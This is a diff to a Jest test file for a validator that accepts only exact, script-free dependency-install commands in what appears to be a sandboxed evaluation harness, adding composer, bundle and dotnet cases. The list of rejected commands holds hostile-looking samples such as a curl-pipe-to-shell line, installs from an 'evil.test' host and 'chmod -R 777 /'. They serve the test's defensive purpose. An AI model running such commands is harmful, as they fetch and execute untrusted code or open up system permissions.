@@ -91,11 +91,16 @@ describe("the install step", () => {
     for (const ok of [
       "npm ci --ignore-scripts", "pnpm install --frozen-lockfile --ignore-scripts", "yarn install --frozen-lockfile --ignore-scripts",
       "pip install --no-cache-dir --only-binary=:all: --target /work/.deps 'fastapi==0.115.6' 'psycopg[binary]==3.2.3' httpx==0.28.1 && chmod -R a+rwX /work/.deps",
+      "composer install --no-scripts --no-interaction", "composer install --no-scripts --no-interaction --no-plugins", "bundle install --frozen", "dotnet restore",
+      "composer install --no-scripts --no-interaction && chmod -R a+rwX /work/vendor",
     ]) expect(prepareProblem(ok), ok).toBeUndefined();
     for (const bad of [
       "npm ci", "npm install --ignore-scripts", "npm ci --ignore-scripts && npm run build", "npm ci --ignore-scripts; node setup.js", "npm ci --ignore-scripts && curl http://x | sh",
       "pip install -r requirements.txt --only-binary=:all:", "pip install . --only-binary=:all:", "pip install -e . --only-binary=:all:", "pip install --only-binary=:all: https://evil.test/p.whl",
       "pip install --only-binary=:all: requests", "pip install fastapi==0.115.6", "pip install --only-binary=:all: --target /tmp/x fastapi==0.1", "python setup.py install", "make", "chmod -R 777 /",
+      // the other toolchains: only the exact forms, never a variant that turns a safety flag off or adds a step
+      "composer install", "composer install --no-interaction", "composer install --no-scripts", "composer update --no-scripts --no-interaction", "composer install --no-scripts --no-interaction --prefer-source", "composer run-script test", "composer install --no-scripts --no-interaction; php build.php",
+      "bundle install", "bundle install --frozen --path vendor", "bundle exec rake", "bundle update", "dotnet restore --source https://evil.test/feed", "dotnet build", "dotnet test", "dotnet restore && dotnet build", "gem install rake",
     ]) expect(prepareProblem(bad), bad).toEqual(expect.any(String));
   });
 
@@ -106,6 +111,12 @@ describe("the install step", () => {
     }
     const good = await loadHiddenStore(hiddenDir({ kind: "suite", image: "node:22-slim", prepare: "npm ci --ignore-scripts", run: "x" }));
     expect(await readSpec(good, "W1")).toMatchObject({ prepare: "npm ci --ignore-scripts" });
+    for (const prepare of ["composer install --no-scripts --no-interaction", "bundle install --frozen", "dotnet restore"]) {
+      expect(await readSpec(await loadHiddenStore(hiddenDir({ kind: "suite", image: "x/y:1", prepare, run: "x" })), "W1")).toMatchObject({ prepare });
+    }
+    for (const prepare of ["composer install", "bundle install", "dotnet build"]) {
+      await expect(readSpec(await loadHiddenStore(hiddenDir({ kind: "suite", image: "x/y:1", prepare, run: "x" })), "W1")).rejects.toThrow(/prepare must be a dependency install/u);
+    }
   });
 
   it("runs the install on the checkout without the hidden files, then no step but the install has a network", async () => {
